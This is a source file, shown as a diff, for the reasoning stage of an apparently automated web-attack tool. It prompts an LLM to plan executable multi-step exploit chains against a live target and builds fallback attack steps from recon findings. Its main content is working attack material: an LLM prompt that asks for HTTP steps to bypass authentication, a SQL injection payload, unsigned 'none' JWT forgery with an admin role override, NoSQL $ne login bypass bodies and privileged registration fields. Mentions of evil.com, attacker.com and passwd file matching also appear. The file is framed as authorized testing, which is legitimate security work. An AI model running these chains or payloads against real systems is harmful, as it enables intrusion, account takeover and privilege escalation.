@@ -1,0 +1,1861 @@
+"""The reasoning stage: Reason -> (propose) -> hand to validator to Act/Observe.
+
+For each target chain pattern (config.CHAIN_DEFINITIONS) it asks the LLM whether
+the normalized recon findings could form that multi-step chain, and if so to emit
+concrete, executable HTTP steps in the schema the validator understands (method/
+path/headers/body/extract/expect/note).
+
+This module is FULLY GENERIC — it works against any web application, not just
+OWASP Juice Shop. The LLM is given ONLY the actual discovered endpoints and must
+reason about them without any app-specific hints or hardcoded paths.
+
+## Strategy (v2 — confidence-based, try-LLM-first)
+
+1. The LLM is asked for a **confidence score** (0.0–1.0) alongside its steps.
+2. If confidence ≥ threshold, the LLM-generated steps are tried **first** against
+   the live target. If they fail, the curated fallback steps are tried as a
+   second attempt.
+3. If confidence < threshold, the curated fallback steps are tried first. If
+   they fail, the LLM-generated steps are tried as a second attempt (because a
+   low-confidence LLM proposal may still discover something novel).
+4. Curated fallbacks are derived dynamically from the discovered endpoints, not
+   hardcoded for any specific application.
+
+This eliminates over-fitting to hard-coded steps while keeping a safety net,
+and allows the LLM to discover novel attack vectors on unseen targets.
+"""
+
+import json
+import math
+import re
+import time as _time_mod
+import urllib.parse
+from reasoning.llm_client import ask_llm
+from reasoning.hypothesis import Hypothesis
+from config.profiles import get_profile
+from reasoning.stack_compat import filter_stack_incompatible_chains
+from config.settings import (
+    CHAIN_TYPES, CHAIN_DEFINITIONS, LLM_CONFIDENCE_THRESHOLD, LLM_RATE_LIMIT_DELAY,
+    LLM_MAX_TOKENS,
+)
+
+# Placeholders are substituted with str.replace (not str.format) so the JSON
+# braces in the template below don't need escaping.
+PROMPT_TEMPLATE = """You are analyzing reconnaissance findings from an authorized security
+assessment of a web application.
+
+## Target application
+You have NO prior knowledge of what this application is — reason ONLY from the findings below.
+Do NOT assume any specific framework, CMS, or application structure.
+
+## Candidate vulnerability chain pattern
+Name: "__CHAIN_TYPE__"
+Definition: __CHAIN_DEF__
+
+## Reconnaissance findings (the ONLY endpoints/data you may reference)
+__FINDINGS__
+
+## Your task
+Decide whether these findings could support a working multi-step chain matching the pattern
+above. If so, output the concrete HTTP steps needed to demonstrate it against the live target.
+
+CRITICAL RULES:
+1. ONLY use endpoint paths that actually appear in the findings above. NEVER invent paths.
+2. Infer the login endpoint, token field, and API conventions from the findings.
+3. If you cannot identify the necessary endpoints from the findings, set plausible=false.
+4. The confidence score must reflect only the evidence in these specific findings.
+5. When an observed script_request includes method, content_type, body_shape, or body_fields,
+   follow that request contract in the proposed step; do not replace JSON with form encoding.
+
+## Step format — each step is an object with these keys:
+  - "method":      HTTP method, e.g. "GET" / "POST"
+  - "path":        request path starting with "/" — MUST exist in the findings
+  - "headers":     object; to reuse a captured value, reference it as {{name}}
+                   e.g. {"Authorization": "Bearer {{token}}"}
+  - "body":        JSON object, form dict, string, or null
+  - "body_format": optional "json" (default) or "form" (for application/x-www-form-urlencoded forms)
+  - "params":      optional query parameters object, e.g. {"id": 1, "Submit": "Submit"}
+  - "extract":     optional object mapping NAME to dot-path in JSON response,
+                   e.g. {"token": "data.token"}
+  - "extract_regex": optional object mapping NAME to regex pattern with capture group,
+                   e.g. {"csrf": "name=['\"]user_token['\"] value=['\"]([^'\"]+)"}
+  - "expect":      success criteria — any of: {"status": 200},
+                   {"status_in": [200,201]}, {"json_has": "some.path"},
+                   {"body_contains": "some text"}, {"body_does_not_contain": "denied"},
+                   {"body_regex": "root:.*:0:0:"},
+                   {"header_has": {"Access-Control-Allow-Origin": "evil.com"}},
+                   {"header_has": {"Location": "attacker.com"}}
+  - "confirm":     optional final-step assertions for the claimed final effect.
+                   Requires "json_equals": {"<observed outcome field>": <expected value>}.
+                   Use only when the field and value establish the specific claimed outcome.
+                   Status codes, missing error text, and field existence are insufficient.
+                   Omit when the evidence supports only a probe observation.
+  - "note":        one line stating what this step proves
+
+## Special step for JWT forgery (only for token-forgery chains)
+Instead of the HTTP keys above, a step may forge a token locally:
+  {"action": "forge_jwt", "strategy": "none",
+   "source": "{{token}}", "overrides": {"data": {"role": "admin"}},
+   "bind": "forged_token", "note": "forge an admin token"}
+Then a later HTTP step uses {"Authorization": "Bearer {{forged_token}}"}.
+Strategies: "none" (unsigned), "hs256_secret", "rs256_key". Use "none" when unsure.
+
+## Response shape (follow this FORMAT exactly — do NOT copy its example values)
+{
+  "plausible": true,
+  "confidence": 0.85,
+  "reasoning": "<why these specific findings support this chain pattern>",
+  "steps": [
+    {"method": "POST", "path": "<auth-endpoint from findings>",
+     "headers": {"Content-Type": "application/json"},
+     "body": {"<field>": "<value>"},
+     "extract": {"token": "<dot.path.to.token>"},
+     "expect": {"json_has": "<dot.path.to.token>"},
+     "note": "<capture a credential/token via the first flaw>"},
+    {"method": "GET", "path": "<protected-resource from findings>",
+     "headers": {"Authorization": "Bearer {{token}}"}, "body": null,
+     "expect": {"status": 200},
+     "note": "<reuse the captured value to reach the second flaw>"}
+  ]
+}
+
+## Rules
+1. Respond with ONLY valid JSON — no markdown fences, no commentary, no trailing commas.
+   Do not use unescaped double quotes inside string values (use single quotes instead).
+2. If no plausible chain of this pattern exists in the findings, respond exactly:
+   {"plausible": false, "confidence": 0.0, "reasoning": "<why not>"}
+3. The "confidence" field (0.0 to 1.0) must reflect ONLY the evidence from the findings above.
+4. For mass-assignment chains, include the privileged field (e.g. "role": "admin") in
+   the registration body.
+5. For SQLi auth bypass, use a standard injection payload like: ' OR '1'='1
+"""
+
+
+def _close_truncated_json(s: str) -> str:
+    """Balance unclosed braces and brackets if an LLM response was truncated."""
+    in_string = False
+    escape = False
+    stack = []
+    for c in s:
+        if escape:
+            escape = False
+            continue
+        if c == "\\":
+            escape = True
+            continue
+        if c == '"':
+            in_string = not in_string
+            continue
+        if in_string:
+            continue
+        if c in "{[":
+            stack.append(c)
+        elif c in "}]":
+            if stack and ((c == "}" and stack[-1] == "{") or (c == "]" and stack[-1] == "[")):
+                stack.pop()
+    if in_string:
+        s += '"'
+    while stack:
+        top = stack.pop()
+        if top == "{":
+            s += "}"
+        elif top == "[":
+            s += "]"
+    return s
+
+
+def _repair_json_syntax(s: str) -> str:
+    """Clean common JSON syntax deviations emitted by LLMs:
+    - Trailing commas before } and ]
+    - Single-line comments (// ...) and multi-line comments (/* ... */)
+    - Python identifiers True/False/None
+    - Unescaped internal double quotes inside reasoning and note values
+    - Truncated closing braces/brackets
+    """
+    # 1. Strip comments
+    s = re.sub(r"/\*.*?\*/", "", s, flags=re.DOTALL)
+    s = re.sub(r"(?<!:)//.*?$", "", s, flags=re.MULTILINE)
+
+    # 2. Fix unescaped quotes inside long text fields (e.g. reasoning, note)
+    def _fix_inner_quotes(match):
+        prefix = match.group(1)
+        content = match.group(2)
+        suffix = match.group(3)
+        cleaned = re.sub(r'(?<!\\)"', "'", content)
+        return prefix + cleaned + suffix
+
+    s = re.sub(
+        r'("(?:reasoning|note)":\s*")(.*?)("(?:\s*,\s*"\w+"|\s*}))',
+        _fix_inner_quotes,
+        s,
+        flags=re.DOTALL,
+    )
+
+    # 3. Remove trailing commas before closing braces/brackets
+    s = re.sub(r",\s*([\]}])", r"\1", s)
+
+    # 4. Convert Python literals to valid JSON
+    s = re.sub(r"\bTrue\b", "true", s)
+    s = re.sub(r"\bFalse\b", "false", s)
+    s = re.sub(r"\bNone\b", "null", s)
+
+    # 5. Balance any truncated brackets
+    s = _close_truncated_json(s)
+    return s
+
+
+def _extract_json(text: str) -> dict | None:
+    """Best-effort extraction of a JSON object from an LLM response."""
+    if not text or not text.strip():
+        return None
+    text = text.strip()
+
+    def _try_parse(candidate: str) -> dict | None:
+        if not candidate:
+            return None
+        # Standard loads with strict=False (allows newlines/control chars in strings)
+        try:
+            val = json.loads(candidate, strict=False)
+            if isinstance(val, dict):
+                return val
+        except Exception:
+            pass
+
+        # Try repaired version
+        repaired = _repair_json_syntax(candidate)
+        try:
+            val = json.loads(repaired, strict=False)
+            if isinstance(val, dict):
+                return val
+        except Exception:
+            pass
+
+        # Try jiter if available
+        try:
+            import jiter
+            val = jiter.from_json(repaired.encode("utf-8"))
+            if isinstance(val, dict):
+                return val
+        except Exception:
+            pass
+
+        # Try ast.literal_eval for Python dict string
+        try:
+            import ast
+            val = ast.literal_eval(repaired)
+            if isinstance(val, dict):
+                return val
+        except Exception:
+            pass
+
+        return None
+
+    # 1. Direct parse attempt
+    res = _try_parse(text)
+    if res is not None:
+        return res
+
+    # 2. Extract from markdown code fences ```json ... ``` or ``` ... ```
+    fenced_blocks = re.findall(r"```(?:json)?\s*([\s\S]*?)\s*```", text)
+    for block in fenced_blocks:
+        res = _try_parse(block.strip())
+        if res is not None:
+            return res
+
+    # 3. Outermost brace search
+    first_brace = text.find("{")
+    last_brace = text.rfind("}")
+    if first_brace != -1 and last_brace > first_brace:
+        res = _try_parse(text[first_brace:last_brace + 1])
+        if res is not None:
+            return res
+
+    # 4. If everything failed, try balancing from the first brace
+    if first_brace != -1:
+        res = _try_parse(text[first_brace:])
+        if res is not None:
+            return res
+
+    return None
+
+
+def _build_prompt(chain_type: str, findings: list[dict]) -> str:
+    return (PROMPT_TEMPLATE
+            .replace("__CHAIN_TYPE__", chain_type)
+            .replace("__CHAIN_DEF__", CHAIN_DEFINITIONS[chain_type])
+            .replace("__FINDINGS__", json.dumps(findings, indent=2)))
+
+
+_CHAIN_SIGNAL_TERMS = {
+    "sqli_auth_bypass_to_idor": ("login", "auth", "signin", "sql", "inject"),
+    "nosql_injection_login": ("login", "auth", "signin", "express", "node"),
+    "credential_login": ("credential_exposure", "credential_candidate_available"),
+    "jwt_forgery_to_admin": ("jwt", "token", "bearer", "jwk", "key"),
+    "mass_assignment_to_admin": ("register", "signup", "users", "account", "role"),
+    "path_traversal_to_secret_leak": ("file", "download", "include", "path", "read"),
+    "ssrf_to_internal_metadata": ("fetch", "proxy", "webhook", "url", "import"),
+    "cors_misconfig_to_data_theft": ("api", "user", "profile", "account", "cors"),
+    "open_redirect_to_auth_theft": ("redirect", "callback", "return", "next", "oauth"),
+    "idor_to_account_takeover": ("user", "profile", "account", "order", "basket"),
+    "ssti_to_rce": ("render", "template", "preview", "search", "query", "greeting"),
+    "python_eval_to_rce": ("python", "flask", "werkzeug", "eval", "exec", "execute",
+                            "formula", "expression", "code", "calculate"),
+    "php_type_juggling_to_auth_bypass": ("login", "auth", "signin", "php"),
+    "insecure_deserialization_to_rce": ("serial", "object", "pickle", "deserialize", "session"),
+    "race_condition_to_privilege": ("coupon", "redeem", "transfer", "claim", "activate", "vote"),
+    "graphql_introspection_to_bola": ("graphql", "gql", "graph"),
+    "prototype_pollution_to_privilege": ("settings", "config", "merge", "prefs", "prototype"),
+    "file_upload_to_rce": ("upload", "multipart", "file_input", "enctype", "image"),
+}
+
+_FAMILY_SIGNAL_CLASSES = {
+    "sqli_auth_bypass_to_idor": {"injection", "authn"},
+    "path_traversal_to_secret_leak": {"exposure"},
+    "cors_misconfig_to_data_theft": {"client_policy"},
+    "file_upload_to_rce": {"exposure", "configuration"},
+}
+
+_FAMILY_SIGNAL_MARKERS = {
+    "sqli_auth_bypass_to_idor": ("sql", "login", "auth", "signin", "inject"),
+    "path_traversal_to_secret_leak": ("file", "download", "include", "traversal", ".env", "passwd"),
+    "cors_misconfig_to_data_theft": ("cors", "origin", "access-control"),
+    "file_upload_to_rce": ("upload", "multipart", "file_input", "enctype"),
+}
+
+
+def _chain_has_signal(chain_type: str, findings: list[dict]) -> bool:
+    """Keep generic-target reasoning focused on evidence-bearing chain families."""
+    if chain_type == "nosql_injection_login":
+        node_stack = any(
+            any(name in str((f.get("response_context") or {}).get("technology", "")).casefold()
+                for name in ("express", "node"))
+            for f in findings if isinstance(f, dict)
+        )
+        return node_stack and _infer_login_submission(findings) is not None
+    if chain_type == "credential_login":
+        exposed_pair_available = any(
+            f.get("type") == "credential_exposure"
+            and f.get("credential_candidate_available") is True
+            for f in findings
+        )
+        return exposed_pair_available and _infer_login_submission(findings) is not None
+    # These families require structured, evidence-bearing signals.  Do not
+    # flatten arbitrary ``detail`` dictionaries: keys such as ``template``,
+    # ``file_input_names`` or ``url`` can describe an unrelated CSS/HTML asset
+    # and must not select an executable chain.
+    structured_signals = {
+        "ssti_to_rce": {
+            "routes": ("/render", "/template", "/preview", "/ssti"),
+            "fields": {"template", "tpl", "template_name"},
+            "explicit": ("ssti", "template_injection", "template-injection"),
+        },
+        "file_upload_to_rce": {
+            "routes": ("/upload", "/file/upload", "/attachment"),
+            "fields": {"file", "upload", "attachment", "image"},
+            "explicit": ("upload", "file_upload", "file-upload"),
+        },
+        "path_traversal_to_secret_leak": {
+            "routes": ("/download", "/include", "/read", "/file", "/path", "/traversal"),
+            "fields": {"file", "path", "filename", "file_path", "filepath"},
+            "explicit": ("traversal", "path_traversal", "path-traversal"),
+        },
+        "ssrf_to_internal_metadata": {
+            "routes": ("/fetch", "/proxy", "/webhook", "/import", "/url", "/load"),
+            "fields": {"url", "uri", "target", "destination", "dest", "webhook"},
+            "explicit": ("ssrf", "server_side_request_forgery", "server-side-request-forgery"),
+        },
+        "open_redirect_to_auth_theft": {
+            "routes": ("/redirect", "/callback", "/oauth", "/out"),
+            "fields": {"next", "return", "return_url", "redirect", "redirect_uri"},
+            "explicit": ("open_redirect", "open-redirect", "redirect"),
+        },
+        "insecure_deserialization_to_rce": {
+            "routes": ("/deserialize", "/deserial", "/serialize", "/pickle"),
+            "fields": {"serialized", "serialize", "object", "pickle", "marshal"},
+            "explicit": ("deserial", "pickle", "objectinputstream", "node-serialize"),
+        },
+    }
+    signal_spec = structured_signals.get(chain_type)
+    if signal_spec:
+        endpoint_types = {"endpoint", "hidden_endpoint", "discovered_endpoint"}
+        for finding in findings:
+            if not isinstance(finding, dict):
+                continue
+            finding_type = str(finding.get("type") or "").casefold()
+            if any(marker in finding_type for marker in signal_spec["explicit"]):
+                return True
+            # Nuclei preserves its classification tags separately; inspect
+            # those values, never the string representation of the whole dict.
+            if str(finding.get("source") or "").casefold() == "nuclei":
+                tags = finding.get("tags") or []
+                if isinstance(tags, str):
+                    tags = re.split(r"[,\s]+", tags)
+                if any(any(marker in str(tag).casefold() for marker in signal_spec["explicit"])
+                       for tag in tags):
+                    return True
+            if finding_type not in endpoint_types:
+                continue
+            value = str(finding.get("value") or "").casefold()
+            if any(marker in value for marker in signal_spec["routes"]):
+                return True
+            detail = finding.get("detail")
+            if not isinstance(detail, dict):
+                continue
+            names = []
+            for key in ("input_names", "body_fields", "parameter_names"):
+                values = detail.get(key) or []
+                if isinstance(values, str):
+                    values = [values]
+                names.extend(str(item).casefold() for item in values)
+            if any(name in signal_spec["fields"] for name in names):
+                return True
+            if chain_type == "file_upload_to_rce":
+                file_fields = detail.get("file_input_names") or []
+                enctype = str(detail.get("enctype") or "").casefold()
+                if file_fields or "multipart/form-data" in enctype:
+                    return True
+        return False
+    terms = _CHAIN_SIGNAL_TERMS.get(chain_type, ())
+    corpus = " ".join(
+        str(value).lower()
+        for finding in findings
+        for value in (finding.get("type", ""), finding.get("value", ""),
+                      finding.get("source", ""), finding.get("detail", ""),
+                      finding.get("response_context", ""))
+    )
+    return any(term in corpus for term in terms)
+
+
+def _chain_is_supported(chain_type: str, findings: list[dict], profile: str) -> bool:
+    """Require positive evidence for the two new bounded login families."""
+    if chain_type in {"nosql_injection_login", "credential_login"}:
+        return _chain_has_signal(chain_type, findings)
+    return bool(get_profile(profile).get("allow_unsignaled_chains") or
+                _chain_has_signal(chain_type, findings))
+
+
+def _family_has_llm_signal(chain_type: str, findings: list[dict]) -> bool:
+    """Avoid an LLM call when retrieved findings cannot support the family."""
+    expected_classes = _FAMILY_SIGNAL_CLASSES.get(chain_type)
+    if not expected_classes:
+        return True
+    for finding in findings:
+        if finding.get("primary_class") not in expected_classes:
+            continue
+        markers = _FAMILY_SIGNAL_MARKERS.get(chain_type)
+        if not markers:
+            return True
+        def value_text(value) -> str:
+            if isinstance(value, dict):
+                return " ".join(value_text(item) for item in value.values())
+            if isinstance(value, (list, tuple, set)):
+                return " ".join(value_text(item) for item in value)
+            return str(value or "")
+
+        corpus = " ".join(value_text(finding.get(key, "")).lower()
+                          for key in ("type", "value", "source", "detail", "response_context"))
+        if any(marker in corpus for marker in markers):
+            return True
+    return False
+
+
+def _fallback_is_route_bound(hypothesis: Hypothesis, findings: list[dict]) -> bool:
+    """Reject deterministic plans that would probe an invented route.
+
+    The fallback library may retain conservative example paths for backwards
+    compatibility and unit fixtures, but live execution must be bound to a
+    route observed in this run.  Model-generated steps are checked separately
+    by ``_sanitize_steps`` and are not subject to this fallback-only filter.
+    """
+    observed = set()
+    for finding in findings:
+        value = str(finding.get("value", ""))
+        parsed = urllib.parse.urlparse(value)
+        path = parsed.path or (value if value.startswith("/") else "")
+        if path:
+            observed.add(path.rstrip("/") or "/")
+    if not observed:
+        return False
+    bound_context_names = set()
+    for step in hypothesis.steps:
+        if isinstance(step, dict):
+            bound_context_names.update((step.get("extract") or {}).keys())
+            bound_context_names.update((step.get("extract_header") or {}).keys())
+            bound_context_names.update((step.get("extract_regex") or {}).keys())
+        if not isinstance(step, dict) or step.get("action") == "forge_jwt":
+            continue
+        path = str(step.get("path", ""))
+        if not path:
+            return False
+        placeholders = set(re.findall(r"\{\{\s*([a-zA-Z0-9_]+)\s*\}\}", path))
+        if placeholders:
+            if placeholders.issubset(bound_context_names):
+                continue
+            return False
+        parsed = urllib.parse.urlparse(path)
+        normalized = parsed.path.rstrip("/") or "/"
+        def related_route(candidate: str) -> bool:
+            # The site root is not evidence for every arbitrary child route.
+            # Other observed parent/child paths may bind parameterized routes
+            # such as /api/users and /api/users/1.
+            if candidate == "/":
+                return normalized == "/"
+            return (
+                normalized.startswith(candidate.rstrip("/") + "/")
+                or candidate.startswith(normalized.rstrip("/") + "/")
+            )
+
+        if normalized not in observed and not any(related_route(candidate) for candidate in observed):
+            return False
+    return True
+
+
+def _unique_id() -> str:
+    """Generate a unique string per run (used for registration email uniqueness)."""
+    return str(int(_time_mod.time() * 1000))
+
+
+def _clean_path(val: str | None) -> str | None:
+    """Ensures a path string is relative (starting with '/'), stripping any scheme/host."""
+    if not val:
+        return val
+    if val.startswith("http://") or val.startswith("https://"):
+        parsed = urllib.parse.urlparse(val)
+        res = parsed.path
+        if parsed.query:
+            res += f"?{parsed.query}"
+        return res if res.startswith("/") else f"/{res}"
+    return val if val.startswith("/") else f"/{val}"
+
+
+def _infer_login_path(findings: list[dict]) -> str | None:
+    """Guess the most likely login/auth endpoint from the findings."""
+    candidates = [
+        f["value"] for f in findings
+        if f.get("type") in ("endpoint", "hidden_endpoint")
+        and any(kw in f.get("value", "").lower()
+                for kw in ("/login", "/auth", "/signin", "/token", "/session", "/user/login", "/rest/user"))
+    ]
+    return _clean_path(candidates[0]) if candidates else None
+
+
+def _infer_login_submission(findings: list[dict]) -> dict | None:
+    """Return a discovered POST login route and its observed request shape."""
+    path_markers = ("/login", "/auth", "/signin", "/sign-in", "/session", "/token")
+    user_names = {"email", "username", "user", "login"}
+    password_names = {"password", "pass", "pwd"}
+    candidates = []
+    for finding in findings:
+        if finding.get("type") not in ("endpoint", "hidden_endpoint", "discovered_endpoint"):
+            continue
+        value = str(finding.get("value") or "")
+        path = _clean_path(value)
+        if not path:
+            continue
+        lowered = path.lower()
+        if any(marker in lowered for marker in ("/register", "/signup", "/reset", "/forgot")):
+            continue
+        detail = finding.get("detail") if isinstance(finding.get("detail"), dict) else {}
+        input_names = [str(name).lower() for name in detail.get("input_names", [])]
+        has_user = bool(user_names.intersection(input_names))
+        has_password = bool(password_names.intersection(input_names))
+        login_named = any(marker in lowered for marker in path_markers)
+        if not login_named and not (has_user and has_password):
+            continue
+        method = str(detail.get("method") or "").upper()
+        if not method:
+            match = re.search(r"\bmethod=([A-Z]+)", str(finding.get("detail") or ""), re.I)
+            method = match.group(1).upper() if match else ""
+        # Require observed POST semantics; a path name alone is not evidence
+        # that the route accepts a login submission.
+        if method != "POST":
+            continue
+        content_type = str(detail.get("content_type") or detail.get("enctype") or "").lower()
+        if "multipart/form-data" in content_type:
+            continue
+        form_mode = (
+            detail.get("reference_kind") == "form"
+            or "application/x-www-form-urlencoded" in content_type
+        )
+        username_field = next((name for name in input_names if name in user_names), "email")
+        password_field = next((name for name in input_names if name in password_names), "password")
+        candidates.append({
+            "path": path,
+            "method": "POST",
+            "form": form_mode,
+            "username_field": username_field,
+            "password_field": password_field,
+        })
+    return candidates[0] if candidates else None
+
+
+def _infer_register_path(findings: list[dict]) -> str | None:
+    """Guess the most likely registration endpoint from the findings."""
+    candidates = [
+        f["value"] for f in findings
+        if f.get("type") in ("endpoint", "hidden_endpoint")
+        and any(kw in f.get("value", "").lower()
+                for kw in ("/register", "/signup", "/users", "/api/users", "/account/create"))
+    ]
+    return _clean_path(candidates[0]) if candidates else None
+
+
+def _infer_protected_path(findings: list[dict], skip: set | None = None) -> str | None:
+    """Pick a plausible protected/admin endpoint from findings (not the login/register path)."""
+    skip = skip or set()
+    clean_skip = {_clean_path(s) for s in skip}
+    for f in findings:
+        v = _clean_path(f.get("value", ""))
+        if f.get("type") in ("endpoint", "hidden_endpoint") and v not in clean_skip:
+            if any(kw in v.lower() for kw in ("/admin", "/users", "/api/users",
+                                               "/basket", "/account", "/profile",
+                                               "/dashboard", "/manage")):
+                return v
+    # Fallback: any authenticated endpoint (status 401/403 found by recon)
+    for f in findings:
+        v = _clean_path(f.get("value", ""))
+        detail = f.get("detail", "")
+        if v not in clean_skip and ("401" in detail or "403" in detail):
+            return v
+    return None
+
+
+def _infer_file_param_path(findings: list[dict]) -> str:
+    """Find an endpoint that handles files or documents, or return a standard test path."""
+    for f in findings:
+        v = _clean_path(f.get("value", ""))
+        if any(kw in v.lower() for kw in ("/file", "/doc", "/download", "/read", "/view", "/include", "/page")):
+            return v
+    return "/download?file="
+
+
+def _infer_upload_form(findings: list[dict]) -> tuple[str | None, str | None]:
+    """Return a discovered multipart form route and its file field, if present."""
+    for finding in findings:
+        detail = finding.get("detail") if isinstance(finding.get("detail"), dict) else {}
+        if detail.get("reference_kind") != "form":
+            continue
+        enctype = str(detail.get("enctype", "")).lower()
+        file_fields = detail.get("file_input_names") or []
+        if "multipart/form-data" in enctype and file_fields:
+            return _clean_path(finding.get("value")), str(file_fields[0])
+    return None, None
+
+
+def _infer_ssrf_path(findings: list[dict]) -> str:
+    """Find an endpoint that fetches URLs or webhooks, or return a standard test path."""
+    for f in findings:
+        v = _clean_path(f.get("value", ""))
+        if any(kw in v.lower() for kw in ("/fetch", "/proxy", "/webhook", "/import", "/url", "/load", "/preview")):
+            return v
+    return "/api/fetch?url="
+
+
+def _infer_redirect_path(findings: list[dict]) -> str:
+    """Find an endpoint handling redirects or logins with return parameters."""
+    for f in findings:
+        v = _clean_path(f.get("value", ""))
+        if any(kw in v.lower() for kw in ("/redirect", "/callback", "/out", "/login", "/oauth")):
+            return v
+    return "/login?next="
+
+
+def _infer_profile_update_path(findings: list[dict]) -> str:
+    """Find an endpoint for user profile or settings modification."""
+    for f in findings:
+        v = _clean_path(f.get("value", ""))
+        if any(kw in v.lower() for kw in ("/user", "/profile", "/account", "/settings")):
+            return v
+    return "/api/users/1"
+
+
+def _infer_template_path(findings: list[dict]) -> str:
+    """Find an endpoint likely to render user-controlled input via a template engine."""
+    for f in findings:
+        v = _clean_path(f.get("value", ""))
+        if any(kw in v.lower() for kw in
+               ("/render", "/template", "/report", "/preview", "/name",
+                "/greeting", "/search", "/query", "/page", "/view")):
+            return v
+    # Fallback: any GET endpoint with a 'name', 'q', 'msg', or 'template' param
+    for f in findings:
+        d = str(f.get("detail", ""))
+        if any(kw in d.lower() for kw in ("name=", "q=", "msg=", "template=", "text=")):
+            return _clean_path(f.get("value", "/search"))
+    return "/search"
+
+
+def _infer_python_eval_surface(findings: list[dict]) -> dict | None:
+    """Find an observed POST form that accepts a code-like expression field."""
+    code_names = {"code", "formula", "expression", "expr", "calculation", "query"}
+    for finding in findings:
+        detail = finding.get("detail") if isinstance(finding.get("detail"), dict) else {}
+        if detail.get("reference_kind") != "form":
+            continue
+        if str(detail.get("method") or "").upper() != "POST":
+            continue
+        fields = [str(name).casefold() for name in detail.get("input_names", [])]
+        field = next((name for name in fields if name in code_names), None)
+        if field:
+            return {"path": _clean_path(finding.get("value")), "field": field, "form": True}
+    # A route/body marker may be available even when the HTML form parser did
+    # not expose its field names. Keep the fallback route-bound to the finding.
+    for finding in findings:
+        detail = finding.get("detail") if isinstance(finding.get("detail"), dict) else {}
+        markers = {str(marker).casefold() for marker in detail.get("surface_markers", [])}
+        path = _clean_path(finding.get("value"))
+        if path and str(detail.get("method") or "").upper() == "POST" and markers & {"execute", "eval", "formula", "code"}:
+            return {"path": path, "field": "code", "form": True}
+    return None
+
+
+def _infer_serialized_param_path(findings: list[dict]) -> str:
+    """Find an endpoint that likely accepts a serialized cookie or body payload."""
+    for f in findings:
+        v = _clean_path(f.get("value", ""))
+        if any(kw in v.lower() for kw in
+               ("/api", "/rest", "/object", "/data", "/upload",
+                "/import", "/deserialize", "/session")):
+            return v
+    return "/api/data"
+
+
+def _infer_state_mutation_path(findings: list[dict]) -> str:
+    """Find an endpoint that performs a stateful mutation — suitable for race condition testing."""
+    for f in findings:
+        v = _clean_path(f.get("value", ""))
+        if any(kw in v.lower() for kw in
+               ("/coupon", "/redeem", "/apply", "/transfer", "/pay",
+                "/vote", "/confirm", "/activate", "/claim", "/use")):
+            return v
+    # Fallback: any POST-accepting endpoint
+    for f in findings:
+        if f.get("type") in ("endpoint", "hidden_endpoint"):
+            d = str(f.get("detail", ""))
+            if "post" in d.lower() or "200" in d:
+                return _clean_path(f.get("value", "/api/action"))
+    return "/api/action"
+
+
+def _infer_graphql_path(findings: list[dict]) -> str:
+    """Find the GraphQL endpoint from discovered findings."""
+    for f in findings:
+        v = _clean_path(f.get("value", ""))
+        if any(kw in v.lower() for kw in ("/graphql", "/gql", "/graph", "/api/graphql")):
+            return v
+    return "/graphql"
+
+
+def _infer_json_merge_path(findings: list[dict]) -> str:
+    """Find an endpoint that merges user-supplied JSON — vulnerable to prototype pollution."""
+    for f in findings:
+        v = _clean_path(f.get("value", ""))
+        if any(kw in v.lower() for kw in
+               ("/settings", "/config", "/prefs", "/update", "/merge",
+                "/user", "/profile", "/account")):
+            return v
+    return "/api/settings"
+
+
+def _get_fallback_hypotheses(findings: list[dict], profile: str = "generic") -> dict[str, Hypothesis]:
+    """Returns generic fallback hypotheses derived from ACTUAL discovered endpoints.
+    These serve as a safety net when LLM-generated steps fail validation.
+    Paths are inferred from the findings, not hardcoded for any specific app.
+    """
+    login_path = _infer_login_path(findings) or "/login"
+    login_submission = _infer_login_submission(findings)
+    register_path = _infer_register_path(findings) or "/register"
+    protected_path = _infer_protected_path(findings, skip={login_path, register_path}) or "/admin"
+    file_path = _infer_file_param_path(findings)
+    ssrf_path = _infer_ssrf_path(findings)
+    redirect_path = _infer_redirect_path(findings)
+    profile_path = _infer_profile_update_path(findings)
+    template_path = _infer_template_path(findings)
+    python_eval_surface = _infer_python_eval_surface(findings)
+    serial_path = _infer_serialized_param_path(findings)
+    state_path = _infer_state_mutation_path(findings)
+    graphql_path = _infer_graphql_path(findings)
+    json_merge_path = _infer_json_merge_path(findings)
+    upload_path, upload_field = _infer_upload_form(findings)
+
+    profile_name = (profile or "generic").lower()
+    profile_spec = get_profile(profile_name)
+    # PHP form applications commonly expose .php endpoints and establish a
+    # cookie session rather than returning a JSON bearer token. Keep the
+    # fallback library usable for JSON APIs while adapting the request shape
+    # to the evidence already present in reconnaissance.
+    form_app = any(
+        str(f.get("value", "")).lower().endswith(".php")
+        or "<form" in str(f.get("detail", "")).lower()
+        or "application/x-www-form-urlencoded" in str(f.get("detail", "")).lower()
+        for f in findings
+    )
+    post_headers = {"Content-Type": "application/x-www-form-urlencoded"} if form_app else {"Content-Type": "application/json"}
+    post_format = "form" if form_app else None
+    cookie_session = form_app
+    uid = _unique_id()
+    reg_domain = profile_spec["registration_domain"]
+    reg_email = f"test_{uid}@{reg_domain}"
+    reg_username = f"testuser_{uid}"
+    reg_pass = "Password123!"
+    registration_body = {"email": reg_email, "username": reg_username, "password": reg_pass}
+    repeat_field = profile_spec.get("registration_repeat_field")
+    if repeat_field in profile_spec.get("registration_fields", ()):
+        registration_body[repeat_field] = reg_pass
+    for field in profile_spec.get("privilege_fields", ()):
+        registration_body[field] = True if field == "isAdmin" else "admin"
+    token_path = profile_spec.get("token_paths", ("token",))[0]
+
+    hypotheses = {
+        "nosql_injection_login": Hypothesis(
+            chain_type="nosql_injection_login",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: send one bounded NoSQL $ne login probe to the observed "
+                f"Express/Node submission route {login_submission['path'] if login_submission else login_path}. "
+                "A response match is an observation; confirmation still needs an authenticated "
+                "effect or a signed lab-oracle match."
+            ),
+            confidence=0.55,
+            source="fallback",
+            steps=[{
+                "method": "POST",
+                "path": login_submission["path"] if login_submission else login_path,
+                "headers": ({"Content-Type": "application/x-www-form-urlencoded"}
+                            if login_submission and login_submission["form"]
+                            else {"Content-Type": "application/json"}),
+                "body": (
+                    {
+                        f"{login_submission['username_field']}[$ne]": "__web_chain_nonexistent__",
+                        f"{login_submission['password_field']}[$ne]": "__web_chain_nonexistent__",
+                    }
+                    if login_submission and login_submission["form"] else {
+                        (login_submission["username_field"] if login_submission else "email"): {"$ne": None},
+                        (login_submission["password_field"] if login_submission else "password"): {"$ne": None},
+                    }
+                ),
+                **({"body_format": "form"} if login_submission and login_submission["form"] else {}),
+                "allow_redirects": False,
+                "expect": {
+                    "status_in": [200, 201, 202, 204, 302, 303],
+                    "body_does_not_contain": [
+                        "invalid credentials", "incorrect password", "login failed",
